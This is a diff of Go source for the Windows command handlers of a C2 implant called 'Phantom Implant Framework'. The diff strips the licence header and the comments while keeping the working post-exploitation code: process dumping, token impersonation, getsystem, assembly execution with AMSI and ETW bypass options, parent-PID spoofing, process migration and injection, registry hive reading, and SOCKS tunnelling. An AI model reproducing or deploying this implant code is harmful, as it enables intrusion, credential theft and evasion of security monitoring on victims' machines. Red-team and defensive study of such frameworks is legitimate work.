@@ -1,22 +1,5 @@
 package handlers
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2019  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"bufio"
@@ -27,9 +10,7 @@ import (
 	"runtime"
 	"strings"
 
-	// {{if .Config.Debug}}
 	"log"
-	// {{end}}
 
 	"os/exec"
 	"syscall"
@@ -54,7 +35,6 @@ import (
 var (
 	windowsHandlers = map[uint32]RPCHandler{
 
-		// Windows Only
 		phantompb.MsgTaskReq:                        taskHandler,
 		phantompb.MsgProcessDumpReq:                 dumpHandler,
 		phantompb.MsgImpersonateReq:                 impersonateHandler,
@@ -76,7 +56,6 @@ var (
 		phantompb.MsgCurrentTokenOwnerReq:           currentTokenOwnerHandler,
 		phantompb.MsgRegistryReadHiveReq:            regReadHiveHandler,
 
-		// Platform specific
 		phantompb.MsgIfconfigReq:            ifconfigHandler,
 		phantompb.MsgScreenshotReq:          screenshotHandler,
 		phantompb.MsgSideloadReq:            sideloadHandler,
@@ -95,7 +74,6 @@ var (
 		phantompb.MsgStartServiceByNameReq:  startServiceByNameHandler,
 		phantompb.MsgMountReq:               mountHandler,
 
-		// Generic
 		phantompb.MsgPing:               pingHandler,
 		phantompb.MsgLsReq:              dirListHandler,
 		phantompb.MsgDownloadReq:        downloadHandler,
@@ -113,29 +91,23 @@ var (
 		phantompb.MsgChtimesReq:         chtimesHandler,
 		phantompb.MsgGrepReq:            grepHandler,
 
-		// Extensions
 		phantompb.MsgRegisterExtensionReq: registerExtensionHandler,
 		phantompb.MsgCallExtensionReq:     callExtensionHandler,
 		phantompb.MsgListExtensionsReq:    listExtensionsHandler,
 
-		// Wasm Extensions - Note that execution can be done via a tunnel handler
 		phantompb.MsgRegisterWasmExtensionReq:   registerWasmExtensionHandler,
 		phantompb.MsgDeregisterWasmExtensionReq: deregisterWasmExtensionHandler,
 		phantompb.MsgListWasmExtensionsReq:      listWasmExtensionsHandler,
 
-		// {{if .Config.IncludeWG}}
-		// Wireguard specific
 		phantompb.MsgWGStartPortFwdReq:   wgStartPortfwdHandler,
 		phantompb.MsgWGStopPortFwdReq:    wgStopPortfwdHandler,
 		phantompb.MsgWGListForwardersReq: wgListTCPForwardersHandler,
 		phantompb.MsgWGStartSocksReq:     wgStartSocksHandler,
 		phantompb.MsgWGStopSocksReq:      wgStopSocksHandler,
 		phantompb.MsgWGListSocksReq:      wgListSocksServersHandler,
-		// {{end}}
 	}
 )
 
-// GetSystemHandlers - Returns a map of the windows system handlers
 func GetSystemHandlers() map[uint32]RPCHandler {
 	return windowsHandlers
 }
@@ -144,9 +116,7 @@ func WrapperHandler(handler RPCHandler, data []byte, resp RPCResponse) {
 	if priv.CurrentToken != 0 {
 		err := syscalls.ImpersonateLoggedOnUser(priv.CurrentToken)
 		if err != nil {
-			// {{if .Config.Debug}}
 			log.Printf("Error: %v\n", err)
-			// {{end}}
 		}
 		runtime.LockOSThread()
 		defer runtime.UnlockOSThread()
@@ -155,22 +125,17 @@ func WrapperHandler(handler RPCHandler, data []byte, resp RPCResponse) {
 	if priv.CurrentToken != 0 {
 		err := priv.TRevertToSelf()
 		if err != nil {
-			// {{if .Config.Debug}}
 			log.Printf("Error: %v\n", err)
-			// {{end}}
 		}
 	}
 }
 
-// ---------------- Windows Handlers ----------------
 
 func dumpHandler(data []byte, resp RPCResponse) {
 	procDumpReq := &phantompb.ProcessDumpReq{}
 	err := proto.Unmarshal(data, procDumpReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 	res, err := procdump.DumpProcess(procDumpReq.Pid)
@@ -189,9 +154,7 @@ func taskHandler(data []byte, resp RPCResponse) {
 	task := &phantompb.TaskReq{}
 	err = proto.Unmarshal(data, task)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
@@ -207,9 +170,7 @@ func impersonateHandler(data []byte, resp RPCResponse) {
 	impersonateReq := &phantompb.ImpersonateReq{}
 	err := proto.Unmarshal(data, impersonateReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 	token, err := priv.Impersonate(impersonateReq.Username)
@@ -228,9 +189,7 @@ func runAsHandler(data []byte, resp RPCResponse) {
 	runAsReq := &phantompb.RunAsReq{}
 	err := proto.Unmarshal(data, runAsReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 	show := 10
@@ -247,18 +206,14 @@ func runAsHandler(data []byte, resp RPCResponse) {
 }
 
 func revToSelfHandler(_ []byte, resp RPCResponse) {
-	//{{if .Config.Debug}}
 	log.Println("Calling revToSelf...")
-	//{{end}}
 	taskrunner.CurrentToken = windows.Token(0)
 	err := priv.RevertToSelf()
 	revToSelf := &phantompb.RevToSelf{}
 	if err != nil {
 		revToSelf.Response = &commonpb.Response{Err: err.Error()}
 	}
-	//{{if .Config.Debug}}
 	log.Println("revToSelf done!")
-	//{{end}}
 	data, err := proto.Marshal(revToSelf)
 	resp(data, err)
 }
@@ -267,9 +222,7 @@ func currentTokenOwnerHandler(data []byte, resp RPCResponse) {
 	tokOwnReq := &phantompb.CurrentTokenOwnerReq{}
 	err := proto.Unmarshal(data, tokOwnReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
@@ -287,9 +240,7 @@ func getsystemHandler(data []byte, resp RPCResponse) {
 	getSysReq := &phantompb.InvokeGetSystemReq{}
 	err := proto.Unmarshal(data, getSysReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 	err = priv.GetSystem(getSysReq.Data, getSysReq.HostingProcess)
@@ -305,9 +256,7 @@ func executeAssemblyHandler(data []byte, resp RPCResponse) {
 	execReq := &phantompb.InvokeExecuteAssemblyReq{}
 	err := proto.Unmarshal(data, execReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 	output, err := taskrunner.ExecuteAssembly(execReq.Data, execReq.Process, execReq.ProcessArgs, execReq.PPid)
@@ -326,9 +275,7 @@ func inProcExecuteAssemblyHandler(data []byte, resp RPCResponse) {
 	execReq := &phantompb.InvokeInProcExecuteAssemblyReq{}
 	err := proto.Unmarshal(data, execReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 	output, err := taskrunner.InProcExecuteAssembly(execReq.Data, execReq.Arguments, execReq.Runtime, execReq.AmsiBypass, execReq.EtwBypass)
@@ -353,9 +300,7 @@ func executeWindowsHandler(data []byte, resp RPCResponse) {
 	execReq := &phantompb.ExecuteWindowsReq{}
 	err = proto.Unmarshal(data, execReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
@@ -371,19 +316,15 @@ func executeWindowsHandler(data []byte, resp RPCResponse) {
 	}
 	cmd := exec.Command(exePath, execReq.Args...)
 
-	// Execute with current token
 	cmd.SysProcAttr = &syscall.SysProcAttr{}
 	if execReq.UseToken {
 		cmd.SysProcAttr.Token = syscall.Token(priv.CurrentToken)
 	}
-	// Hide the window if requested
 	cmd.SysProcAttr.HideWindow = execReq.HideWindow
 	if execReq.PPid != 0 {
 		err := spoof.SpoofParent(execReq.PPid, cmd)
 		if err != nil {
-			// {{if .Config.Debug}}
 			log.Printf("could not spoof parent PID: %v\n", err)
-			// {{end}}
 		}
 	}
 
@@ -423,11 +364,8 @@ func executeWindowsHandler(data []byte, resp RPCResponse) {
 		cmd.Stdout = stdOut
 		cmd.Stderr = stdErr
 		err := cmd.Run()
-		//{{if .Config.Debug}}
 		log.Println(string(stdOutBuff.String()))
-		//{{end}}
 		if err != nil {
-			// Exit errors are not a failure of the RPC, but of the command.
 			if exiterr, ok := err.(*exec.ExitError); ok {
 				execResp.Status = uint32(exiterr.ExitCode())
 			} else {
@@ -463,33 +401,24 @@ func executeWindowsHandler(data []byte, resp RPCResponse) {
 }
 
 func migrateHandler(data []byte, resp RPCResponse) {
-	// {{if .Config.Debug}}
 	log.Println("migrateHandler: RemoteTask called")
-	// {{end}}
 	migrateReq := &phantompb.InvokeMigrateReq{}
 	var migrateResp phantompb.Migrate = phantompb.Migrate{}
 	err := proto.Unmarshal(data, migrateReq)
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
 
 	if migrateReq.Pid == 0 {
 		if migrateReq.ProcName == "" {
-			// {{if .Config.Debug}}
 			log.Println("pid nor process name were specified")
-			// {{end}}
 			migrateResp.Success = false
 			migrateResp.Response = &commonpb.Response{}
 		} else {
-			// Search for the PID, do not need all info about the process
 			processes, err := ps.Processes(false)
 			if err != nil {
-				// {{if .Config.Debug}}
 				log.Printf("failed to list procs %v", err)
-				// {{end}}
 				migrateResp.Success = false
 				migrateResp.Response = &commonpb.Response{}
 			} else {
@@ -500,10 +429,7 @@ func migrateHandler(data []byte, resp RPCResponse) {
 					}
 				}
 				if migrateReq.Pid == 0 {
-					// If the Pid is still zero after grabbing a list of processes, then the process name does not exist
-					// {{if .Config.Debug}}
 					log.Printf("Could not find process with name %s", migrateReq.ProcName)
-					// {{end}}
 					migrateResp.Success = false
 					migrateResp.Response = &commonpb.Response{}
 				}
@@ -513,18 +439,14 @@ func migrateHandler(data []byte, resp RPCResponse) {
 
 	if migrateResp.Response == nil {
 		err = taskrunner.RemoteTask(int(migrateReq.Pid), migrateReq.Data, false)
-		// {{if .Config.Debug}}
 		log.Println("migrateHandler: RemoteTask called")
-		// {{end}}
 		migrateResp = phantompb.Migrate{Success: true, Pid: migrateReq.Pid}
 		if err != nil {
 			migrateResp.Success = false
 			migrateResp.Response = &commonpb.Response{
 				Err: err.Error(),
 			}
-			// {{if .Config.Debug}}
 			log.Println("migrateHandler: RemoteTask failed:", err)
-			// {{end}}
 		}
 	}
 
@@ -537,14 +459,10 @@ func spawnDllHandler(data []byte, resp RPCResponse) {
 	err := proto.Unmarshal(data, spawnReq)
 
 	if err != nil {
-		// {{if .Config.Debug}}
 		log.Printf("error decoding message: %v", err)
-		// {{end}}
 		return
 	}
-	//{{if .Config.Debug}}
 	log.Printf("ProcName: %s\tOffset:%x\tArgs:%s\n", spawnReq.GetProcessName(), spawnReq.GetOffset(), spawnReq.GetArgs())
-	//{{end}}
 	result, err := taskrunner.SpawnDll(spawnReq.GetProcessName(), spawnReq.GetProcessArgs(), spawnReq.GetPPid(), spawnReq.GetData(), spawnReq.GetOffset(), spawnReq.GetArgs(), spawnReq.Kill)
 	spawnResp := &phantompb.SpawnDll{Result: result}
 	if err != nil {
@@ -777,7 +695,6 @@ func regReadHiveHandler(data []byte, resp RPCResponse) {
 	if err != nil {
 		hiveResp.Response.Err = err.Error()
 	}
-	// We might not have a fatal error, so whatever the result (nil or not), assign .Data to it
 	gzipData := bytes.NewBuffer([]byte{})
 	gzipWrite(gzipData, hiveData)
 	hiveResp.Data = gzipData.Bytes()
@@ -798,11 +715,6 @@ func getPrivsHandler(data []byte, resp RPCResponse) {
 
 	response_data := make([]*phantompb.WindowsPrivilegeEntry, len(privsInfo))
 
-	/*
-		Translate the PrivilegeInfo structs into
-		phantompb.WindowsPrivilegeEntry structs and put them in the data
-		that will go back to the server / client
-	*/
 	for index, entry := range privsInfo {
 		var currentEntry phantompb.WindowsPrivilegeEntry
 
@@ -816,7 +728,6 @@ func getPrivsHandler(data []byte, resp RPCResponse) {
 		response_data[index] = &currentEntry
 	}
 
-	// Package up the response
 	getPrivsResp := &phantompb.GetPrivs{
 		PrivInfo:         response_data,
 		ProcessIntegrity: integrity,
@@ -846,12 +757,6 @@ func servicesListHandler(data []byte, resp RPCResponse) {
 	resp(data, err)
 }
 
-// buildServicesResp packages the result of service.ListServices into a
-// phantompb.Services response.  Errors from listing services are not fatal
-// (partial results may still be useful to the operator), so a non-nil error
-// is reported via the Error string field rather than failing the RPC.
-// The nil-check is load-bearing: callers previously called err.Error()
-// unconditionally, crashing the implant when ListServices succeeded cleanly.
 func buildServicesResp(details []*phantompb.ServiceDetails, err error) *phantompb.Services {
 	errStr := ""
 	if err != nil {
@@ -878,7 +783,6 @@ func serviceDetailHandler(data []byte, resp RPCResponse) {
 	}
 	if err != nil {
 		if serviceDetail != nil {
-			// Then we had a non-fatal error
 			serviceDetailResp.Message = err.Error()
 		} else {
 			serviceDetailResp.Response.Err = err.Error()
@@ -910,7 +814,6 @@ func mountHandler(data []byte, resp RPCResponse) {
 	resp(data, err)
 }
 
-// Extensions
 
 func registerExtensionHandler(data []byte, resp RPCResponse) {
 	registerReq := &phantompb.RegisterExtensionReq{}
@@ -945,7 +848,6 @@ func callExtensionHandler(data []byte, resp RPCResponse) {
 		data, err = proto.Marshal(callResp)
 		resp(data, err)
 	})
-	// Only send back synchronously if there was an error
 	if err != nil || !gotOutput {
 		if err != nil {
 			callResp.Response.Err = err.Error()
@@ -971,12 +873,10 @@ func listExtensionsHandler(data []byte, resp RPCResponse) {
 	resp(data, err)
 }
 
-// Stub since Windows doesn't support UID
 func getUid(fileInfo os.FileInfo) string {
 	return ""
 }
 
-// Stub since Windows doesn't support GID
 func getGid(fileInfo os.FileInfo) string {
 	return ""
 }
